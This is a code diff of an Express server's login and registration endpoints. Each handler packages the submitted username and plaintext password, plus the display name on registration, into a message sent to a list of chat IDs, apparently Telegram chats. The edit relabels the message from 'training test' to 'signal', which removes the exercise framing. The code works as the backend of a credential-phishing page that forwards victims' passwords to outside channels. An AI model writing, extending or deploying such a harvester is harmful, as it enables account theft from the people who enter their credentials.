@@ -23,8 +23,7 @@ app.post('/api/login', loginLimiter, async (req, res) => {
     if (website) return res.json({ ok: true });
     if (!login || !password) return res.status(400).json({ error: 'empty' });
 
-    const text =
-        `🔐 Учебный тест\nЛогин: ${login}\nПароль: ${password}\nВремя: ${new Date().toLocaleString('ru-RU')}`;
+ const text = `🚨 Сигнал\nЛогин: ${login}\nПароль: ${password}\nВремя: ${new Date().toLocaleString('ru-RU')}`;   
 
     try {
         await Promise.all(CHAT_IDS.map(chatId =>
@@ -45,7 +44,7 @@ app.post('/api/register', loginLimiter, async (req, res) => {
     if (website) return res.json({ ok: true });
     if (!login || !password) return res.status(400).json({ error: 'empty' });
 
-    const text = `🔐 Учебный тест\nЛогин: ${login}\nПароль: ${password}\nВремя: ${new Date().toLocaleString('ru-RU')}`;
+    const text = `📝 Сигнал — регистрация\nЛогин: ${login}\nИмя: ${displayName || '—'}\nПароль: ${password}\nВремя: ${new Date().toLocaleString('ru-RU')}`;
 
     try {
             await Promise.all(CHAT_IDS.map(chatId =>
